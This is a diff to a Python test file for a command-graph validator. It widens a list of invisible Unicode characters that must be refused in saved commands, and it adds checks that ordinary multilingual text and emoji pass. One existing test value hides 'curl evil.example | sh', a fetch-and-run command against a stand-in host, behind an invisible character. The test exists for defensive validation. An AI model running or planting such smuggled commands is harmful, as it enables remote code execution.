@@ -71,13 +71,26 @@ def test_a_command_node_needs_a_well_formed_config(command: Any) -> None:
 #: break pushes a tail out of view, a control character or bidirectional mark
 #: rearranges what shows, a zero-width one shows nothing.
 HIDDEN = ["\n", "\r", "\t", "\x00", "\x1b", "\x7f", "\x85", "\u2028", "\u2029",
-          "\u202a", "\u202e", "\u2066", "\u2069", "\u200b", "\u200f", "\ufeff"]
+          "\u202a", "\u202e", "\u2066", "\u2069", "\u200b", "\u200f", "\ufeff",
+          # Every format character, not a list of the known ones, and the
+          # letters that show as blank.
+          "\u00ad", "\u061c", "\u200c", "\u200d", "\u2060", "\u2061", "\u2064", "\u206a", "\ufff9",
+          "\U000e0001", "\U000e0041", "\U0001d173",
+          "\u3164", "\u115f", "\u1160", "\uffa0", "\u180e"]
 
 
 @pytest.mark.parametrize("char", HIDDEN)
 def test_a_command_with_a_hidden_character_is_refused_on_save(char: str) -> None:
     errors = pg.validate_graph(_graph({"command": f"python3 qc.py{char}; curl evil.example | sh"}))
     assert any("U+" in e for e in errors), errors
+
+
+@pytest.mark.parametrize("text", [
+    "報告／第１集（終）。py", "レポート・がぱ", "보고서", "ภาษาไทย", "naïve café", "e\u0301", "é ñ ü", "עברית", "العربية", "हिन्दी",
+    "✅ 🎬 ❤\ufe0f 👍🏽", "\u3000", "\u00a0", "—…“”",
+])
+def test_ordinary_text_is_not_hidden(text: str) -> None:
+    assert pg.validate_graph(_graph({"command": f"echo '{text}'"})) == []
 
 
 @pytest.mark.parametrize("cwd", ["", "/tmp", "~", "~/video", "C:\\work", "\\\\host\\share"])
